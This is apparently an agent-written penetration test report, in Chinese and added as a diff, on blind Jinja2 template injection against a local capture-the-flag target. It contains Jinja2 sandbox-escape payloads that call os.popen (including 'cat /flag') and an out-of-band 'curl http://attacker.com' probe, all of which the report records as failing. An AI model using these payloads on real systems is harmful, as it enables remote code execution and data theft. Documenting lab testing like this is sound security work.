@@ -1,0 +1,208 @@
+# SSTI盲注渗透测试执行报告
+
+## 1. 任务概述
+
+### 1.1 测试目标
+
+对目标地址 http://127.0.0.1:32789/ 进行服务端模板注入(SSTI)盲注渗透测试。根据任务描述，目标存在SSTI漏洞但对注入命令的渲染方式存在限制，需采用盲注技术绕过渲染限制并提取flag。
+
+### 1.2 测试范围
+
+- 目标URL: http://127.0.0.1:32789/
+- 测试类型: SSTI盲注渗透测试
+- 验证通道: 时间盲注、布尔盲注、带外(OOB)盲注
+- 预期交付: 成功读取flag并提供完整利用链证据
+
+### 1.3 执行计划
+
+测试按以下阶段执行:
+
+1. **输入点探测与盲注通道验证**: 识别用户可控输入参数，验证三种盲注反馈通道的有效性
+2. **模板引擎指纹识别**: 通过差异化语法探针识别后端模板引擎类型
+3. **沙箱逃逸与Flag提取**: 构造沙箱逃逸载荷，通过盲注通道逐字节提取flag
+4. **漏洞证据整理与RISK记录输出**: 归档已确认漏洞证据及否定结论
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 输入点探测与盲注通道验证
+
+#### 2.1.1 根路径与登录页盲注通道验证 (子任务 1-1-1, 1-1-2)
+
+针对 /login 端点的 username 和 password 参数，依次验证了三种盲注通道:
+
+| 通道类型 | Payload | 响应状态 | 响应时间 | 响应大小 | 结论 |
+|---------|---------|---------|---------|---------|------|
+| 时间盲注 | `{{config.__class__.__init__.__globals__['os'].popen('sleep 3').read()}}` | HTTP 200 | ~20ms | 1900B | FAIL - 无延迟 |
+| 布尔盲注(True) | `{{true}}`, `{{7*7}}` | HTTP 200 | ~20ms | 1900B | FAIL - 无差异 |
+| 布尔盲注(False) | `{{false}}` | HTTP 200 | ~20ms | 1900B | FAIL - 无差异 |
+| 带外盲注 | `curl http://attacker.com` | HTTP 200 | ~20ms | 1900B | FAIL - 无回调 |
+
+**结论**: /login 端点的 username 和 password 字段对标准 Jinja2 `{{}}` 语法不进行模板解析或输出被完全过滤，三种盲注通道均无效。
+
+#### 2.1.2 扩展输入点与反馈模式探测 (子任务 1-1-3)
+
+使用 test:test 凭证登录后，对认证后页面 /profile 进行测试:
+
+- **关键发现**: /profile name 字段存在 Jinja2 SSTI，但输出被HTML转义后字面回显于 /home 页面（`{{7*7}}` 原样显示而非计算结果49）
+- **差异化反馈**: RCE payload `{{config.__class__.__init__.__globals__['os'].popen('sleep 3').read()}}` 触发 HTTP 500 (265B Werkzeug错误页)，而合法输入、纯表达式、未定义变量、语法错误均返回 HTTP 302 (197B 重定向)
+- **引擎确认**: 500错误行为确认后端为 Jinja2 模板引擎
+- **局限**: 500反馈仅对特定运行时异常(访问受限对象属性)敏感，非通用布尔盲注通道
+
+#### 2.1.3 构造500/302条件盲注原语 (子任务 1-1-4)
+
+在 /profile name 字段成功建立初期布尔盲注原语:
+
+- **True分支**: `{% if 1==1 %}{{''.__class__.__mro__[1].__subclasses__()[0].__init__.__globals__}}{% endif %}` -> HTTP 500 (265B)
+- **False分支**: `{% if 1==2 %}{{7*7}}{% endif %}` -> HTTP 302 (197B)
+- **初期判断**: 服务端对 if 块内表达式进行惰性求值，仅当条件为真时解析并触发异常
+
+#### 2.1.4 基于500/302盲注提取Flag (子任务 1-1-5)
+
+此子任务经历了大量迭代验证(76次工具调用)，最终确认盲注原语失效:
+
+**关键诊断结果(v10)**:
+- Jinja2 环境**非惰性求值**: `{% if %}` 块内无论条件真假，TRIGGER(`{{''.__class__.__mro__[1].__subclasses__()}}`)均触发500错误
+- 三元表达式 `{{x if COND else y}}` 同样非惰性，TRIGGER在分支内必报500
+- 所有纯表达式级错误(除零、类型错误、属性缺失、索引越界)被静默处理返回302
+- `config.FLAG` 及其属性/切片/过滤器均可安全访问且返回302
+
+**全输入面验证结果**:
+
+| 输入面 | 测试结果 | 说明 |
+|-------|---------|------|
+| /profile name | 字面存储不渲染 | 包括multipart编码变体，所有payload原样回显 |
+| /profile email/lastname | 字面存储不渲染 | 与name字段行为一致 |
+| /profile loan_amount等数值字段 | 500为类型校验 | Flask float()转换失败，非SSTI解析(abc/空串均500) |
+| /amortization term参数 | WAF拦截 | 返回400 'forbidden characters'，URL编码/Unicode绕过均失败 |
+| /amortization 替代参数名 | 500为未处理异常 | t/te/ter等参数触发500但非SSTI渲染 |
+| URL路径注入 | 全部404 | /profile/{{7*7}}等路径不存在 |
+| Cookie/Header注入 | 无渲染反馈 | Session cookie及自定义header中注入均无差异化响应 |
+
+**结论**: 所有已知输入面均不存在有效的SSTI渲染点或可用的盲注反馈通道，flag提取无法完成。
+
+### 2.2 模板引擎指纹识别 (子任务 1-2)
+
+#### 2.2.1 Jinja2/Twig引擎特征探测 (子任务 1-2-1)
+
+- Jinja2引擎类型已在前序探测中通过AST解析行为(500错误触发)确认
+- 500/302布尔盲注原语已被证伪，无法作为探针反馈载体
+- 本子任务因缺乏可用通道而无法执行实际探测
+
+#### 2.2.2 Java系模板引擎特征探测 (子任务 1-2-2)
+
+- 前序任务已确认目标为 Python/Jinja2 环境(Werkzeug错误页、Jinja2 AST解析行为)
+- Java系引擎(Freemarker/Velocity/Thymeleaf)探测因前提失效而跳过
+
+### 2.3 沙箱逃逸与Flag提取 (子任务 1-3)
+
+#### 2.3.1 沙箱逃逸载荷构造与验证 (子任务 1-3-1)
+
+已尝试的沙箱逃逸路径及结果:
+
+| 逃逸路径 | Payload示例 | 结果 |
+|---------|-----------|------|
+| lipsum.__globals__.os.popen | `{% if lipsum.__globals__.os.popen('id').read() %}...{% endif %}` | HTTP 500 - 被拦截 |
+| cycler.__init__.__globals__ | `{% if cycler.__init__.__globals__.os.popen('cat /flag').read() %}...{% endif %}` | HTTP 500 - 被拦截 |
+| joiner.__init__.__globals__ | 类似结构 | HTTP 500 - 被拦截 |
+| request.application | `request.application.__self__._get_data_for_json.__globals__` | HTTP 500 - 被拦截 |
+| open()文件读取 | `open('/flag').read()` | HTTP 500 - 函数调用被拦截 |
+| __subclasses__()遍历 | `self.__class__.__mro__[1].__subclasses__()` | HTTP 500 - 方法调用被拦截 |
+| request.environ访问 | `request.environ.get('PATH_INFO')` | HTTP 500 - 属性被拦截 |
+| namespace.keys()成员检测 | `'flag' in namespace.keys()` | HTTP 500 - in运算符被拦截 |
+
+**安全可访问对象**: `request.endpoint`, `request.url`, `config.FLAG`, `self.__class__.__mro__[1]`, `namespace.keys()` 均返回302，但无法通过这些路径读取flag内容。
+
+#### 2.3.2 渗透测试最终总结 (子任务 1-3-2)
+
+确认所有已知攻击面均已验证为不可行，flag提取失败。已通过 cybersecurity-risk 工具归档SSTI漏洞证据(中危)及完整否定结论。
+
+### 2.4 攻击面重评估与非SSTI路径探索 (子任务 1-1-7)
+
+在SSTI路径受阻后，进行了全面的非SSTI攻击面排查:
+
+| 测试项 | 方法 | 结果 |
+|-------|------|------|
+| 目录爆破 | 60+常见路径枚举 | 全部404 |
+| JS源码分析 | 提取API端点/隐藏路由 | 仅jQuery/Bootstrap，无自定义API |
+| HTML注释分析 | 检查泄露信息 | 发现test:test凭证，但无特权数据 |
+| IDOR测试 | user_id篡改 | Session签名有效，无法伪造 |
+| 硬编码凭证 | test:test登录验证 | 权限与普通用户一致 |
+| 直接文件访问 | /flag, /flag.txt等 | 全部404 |
+| Flag字符串搜索 | 全页面响应体检索 | 未发现flag字符串 |
+
+### 2.5 漏洞证据整理与RISK记录输出 (子任务 1-4)
+
+- 已通过 cybersecurity-risk 工具记录 /profile name 字段的 Jinja2 SSTI 漏洞证据(严重度: middle)
+- 包含完整的AST解析触发payload、初期500/302盲注原语及沙箱限制详情
+- 所有后续测试点均已在对应子任务总结中标注否定结论及证据
+
+---
+
+## 3. 关键发现汇总
+
+### 3.1 已确认漏洞
+
+| 编号 | 漏洞类型 | 目标端点 | 严重度 | 可利用性 |
+|-----|---------|---------|-------|---------|
+| V-001 | Jinja2 SSTI (AST解析) | POST /profile (name字段) | Middle | 不可利用 |
+
+**V-001 详细说明**:
+- /profile name字段存在Jinja2模板语法解析行为，RCE payload触发HTTP 500错误
+- 但服务端对if块内表达式采用非惰性求值，导致布尔盲注原语失效
+- 所有RCE gadget(lipsum/cycler/joiner/request.application)的__globals__访问及open()/subclasses()调用均被沙箱拦截
+- name字段最终仅字面存储不渲染，无法通过回显获取执行结果
+
+### 3.2 否定结论
+
+| 编号 | 测试项 | 结论 | 证据摘要 |
+|-----|-------|------|---------|
+| N-001 | /login SSTI盲注 | 三通道均无效 | 响应恒为200/1900B/~20ms |
+| N-002 | 500/302布尔盲注原语 | 非惰性求值导致失效 | TRIGGER在false分支仍触发500 |
+| N-003 | /profile数值字段SSTI | 500为Flask类型校验 | abc/空串/合法数值对比验证 |
+| N-004 | /amortization SSTI | WAF拦截+非渲染500 | 400 forbidden chars / 500未处理异常 |
+| N-005 | URL/Cookie/Header注入 | 无渲染反馈 | 全量测试无差异化响应 |
+| N-006 | 非SSTI攻击面 | 全部穷尽且否定 | 目录爆破/JS分析/IDOR/凭证验证 |
+
+### 3.3 自动化脚本产物
+
+测试过程中生成并归档了以下自动化脚本:
+
+- `ssti_blind_extract.py` (v1-v3): 盲注提取脚本迭代版本
+- `ssti_diag_v4.py`, `ssti_diag_v9.py`, `ssti_diag_v10.py`: 盲注原语诊断脚本
+- `ssti_extract_v5.py` - `ssti_extract_v12.py`: 提取策略迭代脚本
+- `find_render_point.py`, `find_render_v2.py`: 渲染点搜索脚本
+- `deep_recon.py`: 深度侦察脚本(目录爆破/JS分析/IDOR)
+- `exploit_creds_idor.py`, `exploit_test_account.py`: 凭证与IDOR测试脚本
+- `test_email_ssti.py`, `test_numeric_expr.py`, `test_url_path_ssti.py` 等: 专项验证脚本
+- `verify_numeric_ssti.py`, `verify_49.py`: 数值字段与误报验证脚本
+
+---
+
+## 4. 结论
+
+### 4.1 总体结果
+
+本次渗透测试**未能获取flag**。对目标 http://127.0.0.1:32789/ 进行了全面、系统的SSTI盲注渗透测试及非SSTI攻击面排查，所有已知攻击面均已验证为不可行。
+
+### 4.2 核心障碍
+
+1. **渲染限制**: /profile name字段虽存在Jinja2 AST解析，但输出被HTML转义后字面存储，不进行二次渲染
+2. **非惰性求值**: Jinja2环境对if块内表达式采用全量预解析，导致基于条件分支的布尔盲注原语彻底失效
+3. **严格沙箱**: 所有__globals__访问、open()调用、subclasses()遍历、environ属性访问均被拦截返回500
+4. **WAF防护**: /amortization端点对term参数实施显式字符过滤，常规绕过手段无效
+5. **无替代入口**: 全应用6个端点(/, /home, /loan_details, /login, /logout, /profile)及/amortization均无可利用的SSTI渲染点
+
+### 4.3 已交付成果
+
+- 完整的测试覆盖报告(含SSTI与非SSTI全量测试记录)
+- SSTI漏洞证据记录(通过cybersecurity-risk工具归档，严重度: middle)
+- 全部否定结论及对应证据链
+- 20+自动化测试脚本归档
+
+### 4.4 建议
+
+- 当前所有已知攻击面已穷尽，建议终止测试或等待新线索
+- 若目标环境发生变更(如新增端点、修改沙箱配置)，可重新评估SSTI利用可行性
+- 建议关注是否存在非HTTP协议入口或未发现的API端点
